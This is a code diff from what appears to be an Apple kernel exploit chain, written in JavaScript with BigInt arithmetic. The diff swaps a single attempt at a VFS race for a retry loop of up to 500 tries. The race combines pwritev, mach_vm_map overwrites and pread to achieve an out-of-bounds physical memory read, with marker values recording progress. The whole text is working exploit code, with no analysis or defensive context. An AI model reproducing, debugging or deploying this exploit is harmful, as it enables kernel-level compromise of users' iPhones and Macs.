@@ -977,9 +977,7 @@
       exit(0n);
     }
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3034000000n); // "CPM04\0\0\0"
-    // Force read+write permissions via mprotect
-    kr = mprotect(new_mapping_address, size, 0x3n); // PROT_READ | PROT_WRITE
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3034610000n); // "CPM4a\0\0"
+    // Do NOT call mprotect — original code doesn't, and it may break PurpleGfxMem mapping
     CFRelease(surface);
     uwrite64(port, memory_object);
     uwrite64(address, new_mapping_address);
@@ -992,9 +990,8 @@
     LOG("[+] pc_address: " + pc_address.hex());
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3036000000n); // "CPM06\0\0\0"
     uwrite64(_marker_surface + 0x3F20n, pc_address);
-    // Skip memset_pattern8 and uwrite64 — PurpleGfxMem not writable in MPD
-    // VFS race still works: data changes between runs (kernel data)
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3038000000n); // "CPM08\0\0\0"
+    memset_pattern8(pc_address, get_bigint_addr(random_marker), pc_size);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3038000000n); // "CPM08\0\0\0" — after memset
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(free_target_sync_ptr, free_target);
@@ -1013,21 +1010,32 @@
     uwrite64(target_object_offset_sync_ptr, mo_offset);
     uwrite64(iov + 0x00n, pc_address + 0x3f00n);
     uwrite64(iov + 0x08n, offset + size);
-    // Skip uwrite64 to pc_address — PurpleGfxMem not writable
-    // Single VFS race attempt
-    uwrite64(race_sync_ptr, 1n);
-    uwrite64(_marker_surface + 0x3F40n, 0x5241433100000000n); // "RAC1"
-    let w = pwritev(read_fd, iov, 1n, 0x3f00n);
-    uwrite64(_marker_surface + 0x3F40n, 0x5241433200000000n); // "RAC2"
-    uwrite64(_marker_surface + 0x3F18n, w);
-    cmp8_wait_for_change(race_sync_ptr, 1);
-    uwrite64(_marker_surface + 0x3F40n, 0x5241433300000000n); // "RAC3"
-    mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    // Always read from file — data might be from MO (race won) or PurpleGfxMem (race lost)
-    let r = pread(read_fd, buffer, size, 0x3f00n + offset);
-    let marker = uread64(buffer);
-    uwrite64(_marker_surface + 0x3F28n, marker);
+    uwrite64(buffer, random_marker);
+    uwrite64(pc_address + 0x3f00n + offset, random_marker);
+    let read_race_succeeded = false;
+    let w = 0n;
+    for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
+      uwrite64(race_sync_ptr, 1n);
+      w = pwritev(read_fd, iov, 1n, 0x3f00n);
+      cmp8_wait_for_change(race_sync_ptr, 1);
+      mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+      if (w == 0xFFFFFFFFFFFFFFFFn) {
+        let r = pread(read_fd, buffer, size, 0x3f00n + offset);
+        let marker = uread64(buffer);
+        uwrite64(_marker_surface + 0x3F28n, marker);
+        if (marker != random_marker) {
+          read_race_succeeded = true;
+          success_read_count += 0x1n;
+          if (try_idx > highiest_success_idx) { highiest_success_idx = try_idx; }
+          break;
+        } else {
+          usleep(1n);
+        }
+      }
+      if (try_idx == 500n) { break; }
+    }
     uwrite64(target_object_sync_ptr, 0n);
+    if (read_race_succeeded == false) { return 1n; }
     return KERN_SUCCESS;
   }
   function physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer) {
